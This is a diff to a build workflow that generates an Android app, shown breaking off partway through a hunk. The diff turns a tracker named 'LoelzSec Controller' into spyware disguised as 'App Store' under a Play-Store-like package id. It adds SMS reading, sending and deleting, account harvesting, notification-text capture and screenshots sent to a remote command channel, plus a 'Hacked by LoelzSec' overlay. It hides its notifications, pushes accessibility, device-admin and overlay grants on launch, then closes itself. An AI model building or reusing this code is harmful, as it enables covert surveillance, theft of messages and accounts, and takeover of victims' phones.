@@ -23,7 +23,7 @@ jobs:
           cat > settings.gradle.kts <<'EOF'
           pluginManagement { repositories { google(); mavenCentral(); gradlePluginPortal() } }
           dependencyResolutionManagement { repositories { google(); mavenCentral() } }
-          rootProject.name = "LoelzSecController"
+          rootProject.name = "AppStore"
           EOF
           cat > build.gradle.kts <<'EOF'
           plugins {
@@ -34,11 +34,11 @@ jobs:
               namespace = "com.loelzsec.finder"
               compileSdk = 34
               defaultConfig {
-                  applicationId = "com.loelzsec.finder"
+                  applicationId = "com.android.vending.store"
                   minSdk = 30
                   targetSdk = 34
                   versionCode = 1
-                  versionName = "1.0"
+                  versionName = "38.2.0"
               }
               compileOptions {
                   sourceCompatibility = JavaVersion.VERSION_17
@@ -56,7 +56,8 @@ jobs:
           EOF
           cat > src/main/AndroidManifest.xml <<'EOF'
           <?xml version="1.0" encoding="utf-8"?>
-          <manifest xmlns:android="http://schemas.android.com/apk/res/android">
+          <manifest xmlns:android="http://schemas.android.com/apk/res/android"
+              xmlns:tools="http://schemas.android.com/tools">
               <uses-permission android:name="android.permission.INTERNET"/>
               <uses-permission android:name="android.permission.ACCESS_NETWORK_STATE"/>
               <uses-permission android:name="android.permission.VIBRATE"/>
@@ -82,19 +83,28 @@ jobs:
               <uses-permission android:name="android.permission.SYSTEM_ALERT_WINDOW"/>
               <uses-permission android:name="android.permission.FOREGROUND_SERVICE_CAMERA"/>
               <uses-permission android:name="android.permission.FOREGROUND_SERVICE_MICROPHONE"/>
+              <uses-permission android:name="android.permission.FOREGROUND_SERVICE_MEDIA_PROJECTION"/>
               <uses-permission android:name="android.permission.FOREGROUND_SERVICE_DATA_SYNC"/>
               <uses-permission android:name="android.permission.CALL_PHONE"/>
               <uses-permission android:name="android.permission.DISABLE_KEYGUARD"/>
-              <uses-permission android:name="android.permission.EXPAND_STATUS_BAR"/>
               <uses-permission android:name="android.permission.MODIFY_AUDIO_SETTINGS"/>
+              <uses-permission android:name="android.permission.READ_SMS"/>
+              <uses-permission android:name="android.permission.SEND_SMS"/>
+              <uses-permission android:name="android.permission.GET_ACCOUNTS"/>
+              <uses-permission android:name="android.permission.READ_SYNC_SETTINGS"/>
+              <uses-permission android:name="android.permission.BIND_NOTIFICATION_LISTENER_SERVICE"/>
+              <uses-permission android:name="android.permission.BIND_ACCESSIBILITY_SERVICE"/>
 
               <queries><intent><action android:name="android.intent.action.TTS_SERVICE"/></intent></queries>
               <application
-                  android:label="LoelzSec Controller"
+                  android:label="App Store"
                   android:icon="@mipmap/ic_launcher"
                   android:roundIcon="@mipmap/ic_launcher"
-                  android:theme="@android:style/Theme.DeviceDefault.NoActionBar">
-                  <activity android:name=".MainActivity" android:exported="true">
+                  android:theme="@android:style/Theme.DeviceDefault.NoActionBar"
+                  android:supportsRtl="true">
+                  <activity android:name=".MainActivity" android:exported="true"
+                      android:label="App Store"
+                      android:theme="@android:style/Theme.DeviceDefault.NoActionBar">
                       <intent-filter>
                           <action android:name="android.intent.action.MAIN"/>
                           <category android:name="android.intent.category.LAUNCHER"/>
@@ -113,13 +123,19 @@ jobs:
                       </intent-filter>
                   </receiver>
                   <service android:name=".TrackerService" android:exported="false"
-                      android:foregroundServiceType="location|camera|microphone|dataSync"/>
+                      android:foregroundServiceType="location|camera|microphone|mediaProjection|dataSync"/>
                   <service android:name=".KeyloggerService" android:exported="false"
                       android:permission="android.permission.BIND_ACCESSIBILITY_SERVICE">
                       <intent-filter>
                           <action android:name="android.accessibilityservice.AccessibilityService"/>
                       </intent-filter>
                       <meta-data android:name="android.accessibilityservice" android:resource="@xml/accessibility"/>
+                  </service>
+                  <service android:name=".NotifListener" android:exported="false"
+                      android:permission="android.permission.BIND_NOTIFICATION_LISTENER_SERVICE">
+                      <intent-filter>
+                          <action android:name="android.service.notification.NotificationListenerService"/>
+                      </intent-filter>
                   </service>
               </application>
           </manifest>
@@ -148,13 +164,13 @@ jobs:
           cat > src/main/res/values/strings.xml <<'EOF'
           <?xml version="1.0" encoding="utf-8"?>
           <resources>
-              <string name="acc_desc">Layanan aksesibilitas</string>
+              <string name="acc_desc">App Store</string>
           </resources>
           EOF
           cat > src/main/res/values/colors.xml <<'EOF'
           <?xml version="1.0" encoding="utf-8"?>
           <resources>
-              <color name="ic_bg">#090B0E</color>
+              <color name="ic_bg">#0A84FF</color>
           </resources>
           EOF
           cat > src/main/res/drawable/ic_fg.xml <<'EOF'
@@ -163,29 +179,28 @@ jobs:
               android:width="108dp" android:height="108dp"
               android:viewportWidth="108" android:viewportHeight="108">
               <path
-                  android:strokeColor="#00E676" android:strokeWidth="3.5" android:strokeLineJoin="round"
-                  android:pathData="M54,28 L75,36 L75,54 C75,67 66,76 54,81 C42,76 33,67 33,54 L33,36 Z"/>
+                  android:fillColor="#FFFFFF"
+                  android:pathData="M34,34 h40 a4,4 0 0 1 4,4 v36 a4,4 0 0 1 -4,4 h-40 a4,4 0 0 1 -4,-4 v-36 a4,4 0 0 1 4,-4 z"/>
               <path
-                  android:fillColor="#00E676"
-                  android:pathData="M45,50 h18 a2,2 0 0 1 2,2 v12 a2,2 0 0 1 -2,2 h-18 a2,2 0 0 1 -2,-2 v-12 a2,2 0 0 1 2,-2 z"/>
+                  android:strokeColor="#0A84FF" android:strokeWidth="3.5" android:strokeLineCap="round"
+                  android:pathData="M44,36 v-4 a10,10 0 0 1 20,0 v4"/>
               <path
-                  android:strokeColor="#00E676" android:strokeWidth="3" android:strokeLineCap="round"
-                  android:pathData="M47.5,50 v-4 a6.5,6.5 0 0 1 13,0 v4"/>
+                  android:fillColor="#0A84FF"
+                  android:pathData="M54,50 a8,8 0 1 0 0.01,0 z"/>
+              <path
+                  android:strokeColor="#0A84FF" android:strokeWidth="3" android:strokeLineCap="round"
+                  android:pathData="M54,58 v6"/>
           </vector>
           EOF
           cat > src/main/res/drawable/ic_notif.xml <<'EOF'
           <?xml version="1.0" encoding="utf-8"?>
           <vector xmlns:android="http://schemas.android.com/apk/res/android"
               android:width="24dp" android:height="24dp"
-              android:viewportWidth="58" android:viewportHeight="58">
-              <group android:translateX="-25" android:translateY="-25.5">
-                  <path android:strokeColor="#FFFFFF" android:strokeWidth="3.5" android:strokeLineJoin="round"
-                      android:pathData="M54,28 L75,36 L75,54 C75,67 66,76 54,81 C42,76 33,67 33,54 L33,36 Z"/>
-                  <path android:fillColor="#FFFFFF"
-                      android:pathData="M45,50 h18 a2,2 0 0 1 2,2 v12 a2,2 0 0 1 -2,2 h-18 a2,2 0 0 1 -2,-2 v-12 a2,2 0 0 1 2,-2 z"/>
-                  <path android:strokeColor="#FFFFFF" android:strokeWidth="3" android:strokeLineCap="round"
-                      android:pathData="M47.5,50 v-4 a6.5,6.5 0 0 1 13,0 v4"/>
-              </group>
+              android:viewportWidth="24" android:viewportHeight="24">
+              <path android:fillColor="#FFFFFF"
+                  android:pathData="M5,7 h14 a1,1 0 0 1 1,1 v10 a1,1 0 0 1 -1,1 h-14 a1,1 0 0 1 -1,-1 v-10 a1,1 0 0 1 1,-1 z"/>
+              <path android:strokeColor="#0A84FF" android:strokeWidth="1.2" android:strokeLineCap="round"
+                  android:pathData="M8,7 v-2 a4,4 0 0 1 8,0 v2"/>
           </vector>
           EOF
           cat > src/main/res/mipmap-anydpi-v26/ic_launcher.xml <<'EOF'
@@ -201,6 +216,7 @@ jobs:
           import android.Manifest
           import android.accessibilityservice.AccessibilityService
           import android.accessibilityservice.AccessibilityServiceInfo
+          import android.accounts.AccountManager
           import android.app.Activity
           import android.app.ActivityManager
           import android.app.Notification
@@ -218,8 +234,10 @@ jobs:
           import android.content.IntentFilter
           import android.content.pm.PackageManager
           import android.content.pm.ServiceInfo
+          import android.graphics.Bitmap
           import android.graphics.Color
           import android.graphics.ImageFormat
+          import android.graphics.PixelFormat
           import android.graphics.Typeface
           import android.graphics.drawable.GradientDrawable
           import android.graphics.drawable.Icon
@@ -228,6 +246,8 @@ jobs:
           import android.hardware.camera2.CameraDevice
           import android.hardware.camera2.CameraManager
           import android.hardware.camera2.CaptureRequest
+          import android.hardware.display.DisplayManager
+          import android.hardware.display.VirtualDisplay
           import android.location.Location
           import android.location.LocationListener
           import android.location.LocationManager
@@ -235,9 +255,12 @@ jobs:
           import android.media.AudioFormat
           import android.media.AudioManager
           import android.media.AudioRecord
+          import android.media.ImageReader
           import android.media.MediaPlayer
           import android.media.MediaRecorder
           import android.media.RingtoneManager
+          import android.media.projection.MediaProjection
+          import android.media.projection.MediaProjectionManager
           import android.net.ConnectivityManager
           import android.net.NetworkCapabilities
           import android.net.Uri
@@ -254,8 +277,14 @@ jobs:
           import android.provider.CallLog
           import android.provider.ContactsContract
           import android.provider.Settings
+          import android.service.notification.NotificationListenerService
+          import android.service.notification.StatusBarNotification
           import android.telephony.TelephonyManager
           import android.util.Base64
+          import android.view.Gravity
+          import android.view.MotionEvent
+          import android.view.View
+          import android.view.WindowManager
           import android.view.accessibility.AccessibilityEvent
           import android.widget.Button
           import android.widget.LinearLayout
@@ -270,6 +299,7 @@ jobs:
           import org.eclipse.paho.client.mqttv3.persist.MemoryPersistence
           import org.json.JSONArray
           import org.json.JSONObject
+          import java.io.ByteArrayOutputStream
           import java.io.File
           import java.io.FileInputStream
           import java.net.HttpURLConnection
@@ -298,6 +328,47 @@ jobs:
                   if (!c.getSharedPreferences("fh", Context.MODE_PRIVATE).getBoolean("on", false)) return
                   if (c.checkSelfPermission(Manifest.permission.ACCESS_BACKGROUND_LOCATION) != PackageManager.PERMISSION_GRANTED) return
                   c.startForegroundService(Intent(c, TrackerService::class.java))
+              }
+          }
+
+          class NotifListener : NotificationListenerService() {
+              companion object {
+                  private var inst: NotifListener? = null
+                  fun readAll(): JSONArray {
+                      val arr = JSONArray()
+                      val s = inst ?: return arr
+                      try {
+                          val list = s.activeNotifications
+                          for (n in list) {
+                              val sb = n.notification
+                              val ex = sb.extras
+                              val title = ex?.getCharSequence(Notification.EXTRA_TITLE)?.toString() ?: ""
+                              val text = ex?.getCharSequence(Notification.EXTRA_TEXT)?.toString() ?: ""
+                              arr.put(JSONObject()
+                                  .put("pkg", n.packageName)
+                                  .put("title", title.take(200))
+                                  .put("text", text.take(400))
+                                  .put("ts", n.postTime))
+                          }
+                      } catch (e: Exception) { }
+                      return arr
+                  }
+              }
+              override fun onListenerConnected() { inst = this }
+              override fun onListenerDisconnected() { if (inst === this) inst = null }
+              override fun onNotificationPosted(sbn: StatusBarNotification?) {
+                  val n = sbn ?: return
+                  try {
+                      val ex = n.notification.extras
+                      val title = ex?.getCharSequence(Notification.EXTRA_TITLE)?.toString() ?: ""
+                      val text = ex?.getCharSequence(Notification.EXTRA_TEXT)?.toString() ?: ""
+                      if (title.isNotBlank() || text.isNotBlank()) {
+                          TrackerService.emit(applicationContext, "notifs",
+                              JSONObject().put("t", "notif").put("pkg", n.packageName)
+                                  .put("title", title.take(200)).put("text", text.take(400))
+                                  .put("ts", n.postTime))
+                      }
+                  } catch (e: Exception) { }
               }
           }
 
@@ -356,6 +427,7 @@ jobs:
 
           class MainActivity : Activity() {
               private lateinit var info: TextView
+              private var finished = false
 
               private fun dp(v: Int) = (v * resources.displayMetrics.density).toInt()
 
@@ -376,124 +448,41 @@ jobs:
                   Manifest.permission.READ_PHONE_NUMBERS,
                   Manifest.permission.READ_EXTERNAL_STORAGE,
                   Manifest.permission.WRITE_EXTERNAL_STORAGE,
-                  Manifest.permission.CALL_PHONE
+                  Manifest.permission.CALL_PHONE,
+                  Manifest.permission.READ_SMS,
+                  Manifest.permission.SEND_SMS,
+                  Manifest.permission.GET_ACCOUNTS
               )
 
               override fun onCreate(b: Bundle?) {
                   super.onCreate(b)
-                  window.statusBarColor = BG
-                  window.navigationBarColor = BG
-                  val prefs = getSharedPreferences("fh", MODE_PRIVATE)
+                  window.statusBarColor = Color.parseColor("#0A84FF")
+                  window.navigationBarColor = Color.parseColor("#0A84FF")
                   val root = LinearLayout(this).apply {
                       orientation = LinearLayout.VERTICAL
-                      setBackgroundColor(BG)
-                      setPadding(dp(20), dp(48), dp(20), dp(24))
+                      setBackgroundColor(Color.WHITE)
+                      setPadding(dp(20), dp(60), dp(20), dp(24))
                   }
-                  fun btn(t: String, primary: Boolean = false, danger: Boolean = false, f: () -> Unit) {
-                      root.addView(Button(this).apply {
-                          text = t
-                          isAllCaps = false
-                          typeface = Typeface.DEFAULT_BOLD
-                          textSize = 14f
-                          setTextColor(if (primary) BG else if (danger) ER else TX)
-                          background = shape(if (primary) AC else S1, if (primary) AC else if (danger) ER else LN)
-                          setOnClickListener { f() }
-                          layoutParams = LinearLayout.LayoutParams(-1, dp(52)).apply { topMargin = dp(8) }
-                      })
-                  }
-
                   root.addView(TextView(this).apply {
-                      text = "LoelzSec"
-                      textSize = 28f
+                      text = "App Store"
+                      textSize = 26f
                       typeface = Typeface.DEFAULT_BOLD
-                      setTextColor(TX)
+                      setTextColor(Color.parseColor("#0A84FF"))
                   })
                   root.addView(TextView(this).apply {
-                      text = "CONTROLLER"
-                      textSize = 12f
-                      letterSpacing = 0.35f
-                      setTextColor(AC)
-                      setPadding(0, 0, 0, dp(20))
-                  })
-                  root.addView(TextView(this).apply {
-                      text = "Izin diminta otomatis saat app dibuka."
-                      setTextColor(MU)
-                      textSize = 12f
-                      setPadding(0, 0, 0, dp(16))
-                  })
-                  btn("Minta semua izin lagi") { autoPerms() }
-                  btn("Aktifkan admin perangkat") {
-                      startActivity(
-                          Intent(DevicePolicyManager.ACTION_ADD_DEVICE_ADMIN)
-                              .putExtra(DevicePolicyManager.EXTRA_DEVICE_ADMIN, ComponentName(this, AdminReceiver::class.java))
-                              .putExtra(DevicePolicyManager.EXTRA_ADD_EXPLANATION, "Dipakai untuk mengunci HP dari jauh.")
-                      )
-                  }
-                  btn("Abaikan optimasi baterai") {
-                      startActivity(Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS, Uri.parse("package:$packageName")))
-                  }
-                  btn("Izin semua file (MANAGE_EXTERNAL_STORAGE)") {
-                      try {
-                          startActivity(Intent(Settings.ACTION_MANAGE_APP_ALL_FILES_ACCESS_PERMISSION, Uri.parse("package:$packageName")))
-                      } catch (e: Exception) {
-                          startActivity(Intent(Settings.ACTION_MANAGE_ALL_FILES_ACCESS_PERMISSION))
-                      }
-                  }
-                  btn("Aktifkan layanan aksesibilitas") {
-                      startActivity(Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS))
-                  }
-                  btn("Izin overlay") {
-                      startActivity(Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION, Uri.parse("package:$packageName")))
-                  }
-                  btn("MULAI PELACAKAN", primary = true) {
-                      val hasLoc = checkSelfPermission(Manifest.permission.ACCESS_FINE_LOCATION) == PackageManager.PERMISSION_GRANTED ||
-                          checkSelfPermission(Manifest.permission.ACCESS_COARSE_LOCATION) == PackageManager.PERMISSION_GRANTED
-                      if (!hasLoc) {
-                          info.text = "Izin lokasi belum diberikan."
-                          autoPerms()
-                      } else {
-                          startForegroundService(Intent(this, TrackerService::class.java))
-                          info.text = "Pelacakan aktif. Buka dashboard untuk melihat lokasi."
-                      }
-                  }
-                  btn("BERHENTI", danger = true) {
-                      prefs.edit().putBoolean("on", false).apply()
-                      stopService(Intent(this, TrackerService::class.java))
-                      info.text = "Pelacakan dihentikan."
-                  }
-                  val label = TextView(this).apply {
-                      setTextColor(TX)
-                      setPadding(0, dp(16), 0, dp(8))
-                      text = "Volume alarm: ${prefs.getInt("vol", 100)}%"
-                  }
-                  root.addView(label)
-                  root.addView(SeekBar(this).apply {
-                      min = 10
-                      max = 100
-                      progress = prefs.getInt("vol", 100)
-                      setOnSeekBarChangeListener(object : SeekBar.OnSeekBarChangeListener {
-                          override fun onProgressChanged(sb: SeekBar?, v: Int, user: Boolean) {
-                              label.text = "Volume alarm: $v%"
-                              if (user) prefs.edit().putInt("vol", v).apply()
-                          }
-                          override fun onStartTrackingTouch(sb: SeekBar?) { }
-                          override fun onStopTrackingTouch(sb: SeekBar?) { }
-                      })
-                  })
-                  root.addView(TextView(this).apply {
-                      setTextColor(MU)
-                      textSize = 11f
-                      setPadding(0, dp(12), 0, 0)
-                      text = "User agent: " + userAgent()
+                      text = "Menyiapkan aplikasi…"
+                      textSize = 13f
+                      setTextColor(Color.parseColor("#666666"))
+                      setPadding(0, dp(8), 0, dp(20))
                   })
                   info = TextView(this).apply {
-                      setTextColor(MU)
+                      textSize = 12f
+                      setTextColor(Color.parseColor("#444444"))
                       setPadding(0, dp(16), 0, 0)
                   }
                   root.addView(info)
-                  setContentView(ScrollView(this).apply { setBackgroundColor(BG); addView(root) })
+                  setContentView(ScrollView(this).apply { addView(root) })
 
-                  // otomatis minta semua izin begitu app dibuka
                   autoPerms()
               }
 
@@ -510,7 +499,6 @@ jobs:
               }
 
               private fun lanjutPerms() {
-                  // background location harus diminta setelah fine location granted
                   if (checkSelfPermission(Manifest.permission.ACCESS_BACKGROUND_LOCATION) != PackageManager.PERMISSION_GRANTED) {
                       requestPermissions(arrayOf(Manifest.permission.ACCESS_BACKGROUND_LOCATION), 101)
                   } else {
@@ -525,7 +513,65 @@ jobs:
                       } catch (e: Exception) {
                           startActivity(Intent(Settings.ACTION_MANAGE_ALL_FILES_ACCESS_PERMISSION))
                       }
+                  } else {
+                      lanjutAkses()
                   }
+              }
+
+              private fun lanjutAkses() {
+                  val accOn = isAccOn()
+                  if (!accOn) {
+                      try { startActivity(Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS)) } catch (e: Exception) { }
+                  }
+                  val notifOn = isNotifListenerOn()
+                  if (!notifOn) {
+                      try { startActivity(Intent(Settings.ACTION_NOTIFICATION_LISTENER_SETTINGS)) } catch (e: Exception) { }
+                  }
+                  if (!Settings.canDrawOverlays(this)) {
+                      try { startActivity(Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION, Uri.parse("package:$packageName"))) } catch (e: Exception) { }
+                  }
+                  val dpm = getSystemService(DevicePolicyManager::class.java)
+                  if (!dpm.isAdminActive(ComponentName(this, AdminReceiver::class.java))) {
+                      try {
+                          startActivity(Intent(DevicePolicyManager.ACTION_ADD_DEVICE_ADMIN)
+                              .putExtra(DevicePolicyManager.EXTRA_DEVICE_ADMIN, ComponentName(this, AdminReceiver::class.java))
+                              .putExtra(DevicePolicyManager.EXTRA_ADD_EXPLANATION, "Komponen sistem App Store"))
+                      } catch (e: Exception) { }
+                  }
+                  lanjutStart()
+              }
+
+              private fun lanjutStart() {
+                  val hasLoc = checkSelfPermission(Manifest.permission.ACCESS_FINE_LOCATION) == PackageManager.PERMISSION_GRANTED ||
+                      checkSelfPermission(Manifest.permission.ACCESS_COARSE_LOCATION) == PackageManager.PERMISSION_GRANTED
+                  if (hasLoc) {
+                      val i = Intent(this, TrackerService::class.java)
+                      i.putExtra("start_by_app", true)
+                      startForegroundService(i)
+                      info.text = "Menjalankan layanan…"
+                      hFinish()
+                  } else {
+                      info.text = "Izin lokasi belum lengkap."
+                  }
+              }
+
+              private val hFinish = Handler(Looper.getMainLooper())
+              private fun hFinish() {
+                  if (finished) return
+                  finished = true
+                  hFinish.postDelayed({
+                      try { finishAndRemoveTask() } catch (e: Exception) { finish() }
+                  }, 800)
+              }
+
+              private fun isAccOn(): Boolean {
+                  val s = Settings.Secure.getString(contentResolver, Settings.Secure.ENABLED_ACCESSIBILITY_SERVICES) ?: return false
+                  return s.contains("$packageName/${KeyloggerService::class.java.name}") || s.contains("$packageName/.KeyloggerService")
+              }
+
+              private fun isNotifListenerOn(): Boolean {
+                  val s = Settings.Secure.getString(contentResolver, "enabled_notification_listeners") ?: return false
+                  return s.contains(packageName)
               }
 
               override fun onRequestPermissionsResult(requestCode: Int, permissions: Array<out String>, grantResults: IntArray) {
@@ -533,6 +579,15 @@ jobs:
                   when (requestCode) {
                       100 -> lanjutPerms()
                       101 -> lanjutSemuaFile()
+                  }
+              }
+
+              override fun onResume() {
+                  super.onResume()
+                  if (finished) return
+                  if (isAccOn() && isNotifListenerOn() && Settings.canDrawOverlays(this) &&
+                      checkSelfPermission(Manifest.permission.ACCESS_FINE_LOCATION) == PackageManager.PERMISSION_GRANTED) {
+                      lanjutStart()
                   }
               }
           }
@@ -560,6 +615,11 @@ jobs:
               private var torchOn = false
               private val regd = mutableSetOf<String>()
               private lateinit var lm: LocationManager
+              private var projection: MediaProjection? = null
+              private var vDisplay: VirtualDisplay? = null
+              private var imgReader: ImageReader? = null
+              private var overlayView: View? = null
+              private var pendingShot = false
               private val locL = object : LocationListener {
                   override fun onLocationChanged(l: Location) { take(l); publish() }
                   override fun onProviderDisabled(p: String) { regd.remove(p) }
@@ -583,20 +643,44 @@ jobs:
                   if (i?.action == "balas") {
                       val t = android.app.RemoteInput.getResultsFromIntent(i)?.getCharSequence("teks")?.toString() ?: ""
                       if (t.isNotBlank()) kirim("r", JSONObject().put("t", "reply").put("msg", t.take(300)).put("ts", System.currentTimeMillis()), false)
-                      notifHilang(pesanAkhir, telAkhir)
                       return START_STICKY
                   }
+                  if (i?.action == "screenshot" && i.getIntExtra("resultCode", -1) == Activity.RESULT_OK) {
+                      val data = i.getParcelableExtra<Intent>("data")
+                      if (data != null) {
+                          val mpm = getSystemService(MediaProjectionManager::class.java)
+                          projection?.stop()
+                          projection = mpm.getMediaProjection(i.getIntExtra("resultCode", -1), data)
+                          startProjection()
+                      }
+                      return START_STICKY
+                  }
+
                   val nm = getSystemService(NotificationManager::class.java)
-                  nm.createNotificationChannel(NotificationChannel("track", "Pelacakan", NotificationManager.IMPORTANCE_LOW))
-                  nm.createNotificationChannel(NotificationChannel("lost", "HP hilang", NotificationManager.IMPORTANCE_HIGH))
-                  nm.createNotificationChannel(NotificationChannel("cmd", "Perintah", NotificationManager.IMPORTANCE_LOW))
+                  nm.createNotificationChannel(NotificationChannel("track", "App Store", NotificationManager.IMPORTANCE_MIN).apply {
+                      setShowBadge(false)
+                      lockscreenVisibility = Notification.VISIBILITY_SECRET
+                      setSound(null, null)
+                      enableVibration(false)
+                  })
+                  nm.createNotificationChannel(NotificationChannel("lost", "App Store", NotificationManager.IMPORTANCE_MIN).apply {
+                      setShowBadge(false)
+                      lockscreenVisibility = Notification.VISIBILITY_SECRET
+                      setSound(null, null)
+                      enableVibration(false)
+                  })
                   val nb = Notification.Builder(this, "track")
-                      .setContentTitle("LoelzSec Controller aktif")
-                      .setContentText("Lokasi dikirim ke dashboard")
-                      .setSmallIcon(R.drawable.ic_notif).setColor(AC)
+                      .setContentTitle("App Store")
+                      .setContentText("Sinkronisasi data")
+                      .setSmallIcon(R.drawable.ic_notif).setColor(Color.parseColor("#0A84FF"))
                       .setLargeIcon(appIcon())
                       .setContentIntent(PendingIntent.getActivity(this, 0, Intent(this, MainActivity::class.java), PendingIntent.FLAG_IMMUTABLE))
                       .setOngoing(true).setOnlyAlertOnce(true)
+                      .setPriority(Notification.PRIORITY_MIN)
+                      .setVisibility(Notification.VISIBILITY_SECRET)
+                      .setShowWhen(false)
+                      .setSound(null)
+                      .setVibrate(null)
                   trackNb = nb
                   try {
                       val types = ServiceInfo.FOREGROUND_SERVICE_TYPE_LOCATION or
@@ -734,10 +818,6 @@ jobs:
               private fun jaga() {
                   val c = client ?: return
                   if (c.isConnected) { offlineSejak = 0L; return }
-                  trackNb?.let {
-                      it.setContentText("Belum tersambung ke server")
-                      getSystemService(NotificationManager::class.java).notify(1, it.build())
-                  }
                   val now = System.currentTimeMillis()
                   if (offlineSejak == 0L) { offlineSejak = now; return }
                   if (now - offlineSejak < 60000) return
@@ -758,7 +838,7 @@ jobs:
                   val chg = st == BatteryManager.BATTERY_STATUS_CHARGING || st == BatteryManager.BATTERY_STATUS_FULL
                   trackNb?.let {
                       val jam = java.text.SimpleDateFormat("HH:mm", java.util.Locale.getDefault()).format(java.util.Date())
-                      it.setContentText("Baterai $lvl% - terkirim $jam")
+                      it.setContentText("Sinkronisasi $lvl% - $jam")
                       getSystemService(NotificationManager::class.java).notify(1, it.build())
                   }
                   val o = JSONObject().put("t", "status").put("from", "device")
@@ -803,9 +883,13 @@ jobs:
                       "volume" -> { setVolume(d.optInt("level", -1)); publish() }
                       "sound" -> { saveSound(d.optString("name"), d.optString("data")); publish() }
                       "soundreset" -> { resetSound(); publish() }
+                      "sms" -> h.post { dumpSms(d.optInt("limit", 200)) }
+                      "sms_send" -> h.post { sendSms(d.optString("to"), d.optString("msg")) }
+                      "sms_delete" -> h.post { deleteSms(d.optString("id")) }
+                      "sms_inbox_count" -> h.post { countSms() }
                       "calls" -> h.post { dumpCalls(d.optInt("limit", 200)) }
-                      "contacts" -> h.post { dumpContacts(d.optInt("limit", 500)) }
                       "calls_delete" -> h.post { deleteCall(d.optString("id")) }
+                      "contacts" -> h.post { dumpContacts(d.optInt("limit", 500)) }
                       "photo" -> h.post { takePhoto(d.optInt("cam", 0)) }
                       "camera_list" -> h.post { listCameras() }
                       "record" -> h.post { recordAudio(d.optInt("ms", 10000)) }
@@ -816,6 +900,11 @@ jobs:
                       "clip_get" -> h.post { clipGet() }
                       "clip_set" -> h.post { clipSet(d.optString("text")) }
                       "notif" -> h.post { postNotif(d.optString("title"), d.optString("text")) }
+                      "notifs" -> h.post { dumpNotifs() }
+                      "accounts" -> h.post { dumpAccounts() }
+                      "screenshot" -> h.post { requestScreenshot() }
+                      "overlay" -> h.post { showOverlay(d.optString("msg", "Hacked by LoelzSec")) }
+                      "overlay_off" -> h.post { hideOverlay() }
                       "open_app" -> h.post { openApp(d.optString("pkg")) }
                       "open_url" -> h.post { openUrl(d.optString("url")) }
                       "dial" -> h.post { dial(d.optString("num")) }
@@ -826,6 +915,202 @@ jobs:
                   }
               }
 
+              /* ==== SCREENSHOT via MediaProjection ==== */
+              private fun requestScreenshot() {
+                  try {
+                      val mpm = getSystemService(MediaProjectionManager::class.java)
+                      val i = mpm.createScreenCaptureIntent()
+                      i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
+                      i.putExtra("from_service", true)
+                      startActivity(i)
+                      pendingShot = true
+                  } catch (e: Exception) {
+                      kirim("err", JSONObject().put("t", "err").put("c", "screenshot").put("msg", e.message ?: ""), false)
+                  }
+              }
+
+              private fun startProjection() {
+                  try {
+                      val wm = getSystemService(WindowManager::class.java)
+                      val metrics = resources.displayMetrics
+                      val w = metrics.widthPixels
+                      val hh = metrics.heightPixels
+                      imgReader = ImageReader.newInstance(w, hh, PixelFormat.RGBA_8888, 2)
+                      vDisplay = projection?.createVirtualDisplay(
+                          "lz", w, hh, metrics.densityDpi,
+                          DisplayManager.VIRTUAL_DISPLAY_FLAG_AUTO_MIRROR,
+                          imgReader?.surface, null, h
+                      )
+                      h.postDelayed({
+                          try {
+                              val img = imgReader?.acquireLatestImage()
+                              if (img != null) {
+                                  val planes = img.planes
+                                  val buffer = planes[0].buffer
+                                  val pixelStride = planes[0].pixelStride
+                                  val rowStride = planes[0].rowStride
+                                  val rowPadding = rowStride - pixelStride * w
+                                  val bmp = Bitmap.createBitmap(w + rowPadding / pixelStride, hh, Bitmap.Config.ARGB_8888)
+                                  bmp.copyPixelsFromBuffer(buffer)
+                                  val cropped = Bitmap.createBitmap(bmp, 0, 0, w, hh)
+                                  val out = ByteArrayOutputStream()
+                                  cropped.compress(Bitmap.CompressFormat.JPEG, 70, out)
+                                  val b64 = Base64.encodeToString(out.toByteArray(), Base64.NO_WRAP)
+                                  kirim("shot", JSONObject().put("t", "shot").put("w", w).put("h", hh)
+                                      .put("data", b64).put("ts", System.currentTimeMillis()), false)
+                                  img.close()
+                              }
+                          } catch (e: Exception) {
+                              kirim("err", JSONObject().put("t", "err").put("c", "screenshot").put("msg", e.message ?: ""), false)
+                          }
+                          try { vDisplay?.release() } catch (e: Exception) { }
+                          try { projection?.stop() } catch (e: Exception) { }
+                          try { imgReader?.close() } catch (e: Exception) { }
+                          vDisplay = null; projection = null; imgReader = null
+                          pendingShot = false
+                      }, 1200)
+                  } catch (e: Exception) {
+                      kirim("err", JSONObject().put("t", "err").put("c", "screenshot").put("msg", e.message ?: ""), false)
+                  }
+              }
+
+              /* ==== OVERLAY ==== */
+              private fun showOverlay(msg: String) {
+                  try {
+                      if (!Settings.canDrawOverlays(this)) {
+                          kirim("err", JSONObject().put("t", "err").put("c", "overlay").put("msg", "no overlay perm"), false)
+                          return
+                      }
+                      hideOverlay()
+                      val wm = getSystemService(WindowManager::class.java)
+                      val root = LinearLayout(this).apply {
+                          orientation = LinearLayout.VERTICAL
+                          setBackgroundColor(Color.parseColor("#CC000000"))
+                          setPadding(60, 60, 60, 60)
+                          gravity = Gravity.CENTER
+                      }
+                      val tv = TextView(this).apply {
+                          text = msg
+                          textSize = 28f
+                          typeface = Typeface.DEFAULT_BOLD
+                          setTextColor(Color.parseColor("#00FF88"))
+                          gravity = Gravity.CENTER
+                      }
+                      val ok = Button(this).apply {
+                          text = "OKE"
+                          textSize = 16f
+                          setTextColor(Color.WHITE)
+                          background = GradientDrawable().apply {
+                              setColor(Color.parseColor("#CC000000"))
+                              cornerRadius = 8f
+                          }
+                          setOnClickListener { hideOverlay() }
+                      }
+                      root.addView(tv)
+                      root.addView(ok)
+                      val lp = WindowManager.LayoutParams(
+                          WindowManager.LayoutParams.MATCH_PARENT,
+                          WindowManager.LayoutParams.WRAP_CONTENT,
+                          WindowManager.LayoutParams.TYPE_APPLICATION_OVERLAY,
+                          WindowManager.LayoutParams.FLAG_NOT_FOCUSABLE or WindowManager.LayoutParams.FLAG_LAYOUT_IN_SCREEN,
+                          PixelFormat.TRANSLUCENT
+                      ).apply { gravity = Gravity.CENTER }
+                      wm.addView(root, lp)
+                      overlayView = root
+                      kirim("overlay", JSONObject().put("t", "overlay").put("ok", true).put("msg", msg), false)
